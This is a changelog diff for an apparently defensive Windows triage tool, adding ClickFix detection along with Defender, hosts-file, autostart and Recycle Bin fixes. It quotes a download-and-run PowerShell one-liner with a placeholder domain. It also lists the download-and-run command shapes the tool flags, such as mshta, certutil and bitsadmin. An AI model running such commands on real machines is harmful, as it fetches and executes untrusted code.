@@ -6,6 +6,18 @@ The format follows [Keep a Changelog](https://keepachangelog.com/); versions use
 
 ## [Unreleased]
 
+### Fixed
+Found on one Windows machine in ordinary use that had been the target of ClickFix lures (docs/VALIDATION.md, "A machine with a ClickFix attempt").
+- **A command typed into Win+R that downloads and runs code is High (Windows).** `powershell iex(iwr <domain>/check -UseBasicParsing)` sat in RunMRU as an ordinary Review. `Test-RunDialogDownloadRun` now recognises the ClickFix shapes - `iex`/`Invoke-Expression` with a web cmdlet, `mshta` with a URL, a WebDAV `\\host@SSL\` path, `certutil -urlcache` / `bitsadmin /transfer`, encoded PowerShell - and the finding says the account should be treated as compromised until what it fetched is known. Other Run-dialog commands stay Review.
+- **A Defender detection on a command line is no longer "usually normal" (Windows).** Defender's `Trojan:Win32/SuspClickFix` on a `conhost --headless cmd` line was removed, and because it was "stopped" it went to the usually-normal group. A `CmdLine:` item means the command was already running, so the message now reads `...; it stopped a command line that had already started` and stays among the findings that need attention, with a pointer to RunMRU.
+- **An unresolved Defender action is read from its number, and Defender's own Low is not High (Windows).** The 1117 `Action Name` arrived as `%%809`, was not recognised as an action, and a Low-severity PUA on a national e-signature client became High. `Get-DefenderActionName` falls back to `Action ID` (Clean, Quarantine, Remove, Allow, No action, Block); a Low detection is Review.
+- **The Recycle Bin listing is bounded (Windows).** 153 items took 265 seconds through the shell, three quarters of the run. `deleted` now stops after 30 seconds and records how many items it did not reach.
+- **An autostart that runs a script from ProgramData is raised (Windows).** Programs there stay quiet (game launchers live there), but a scheduled task running `%ProgramData%\...\*.cmd` - the shape of an unofficial activator - was not raised at all.
+- **hosts entries for government, military, bank or e-signature names are called out, and a redirect of one is High (both editions).** A single blocking entry for a national e-signature API read like an ad blocker. `Get-HostsSensitiveName` / `hosts_sensitive` name such entries in the finding; a redirect of one raises it to High.
+
+### Tests
+- `tests/Test-ClickFix.ps1` (Run-dialog shapes, Defender actions), `tests/Test-HostsSensitive.ps1` and `tests/test-hosts-sensitive.sh` (one shared fixture), three ProgramData cases in `Test-AutostartTarget.ps1`, the command-line Defender case in `usually-normal-cases.tsv`. 78 test scripts.
+
 ## [1.17.6] — 2026-12-14
 
 ### Fixed
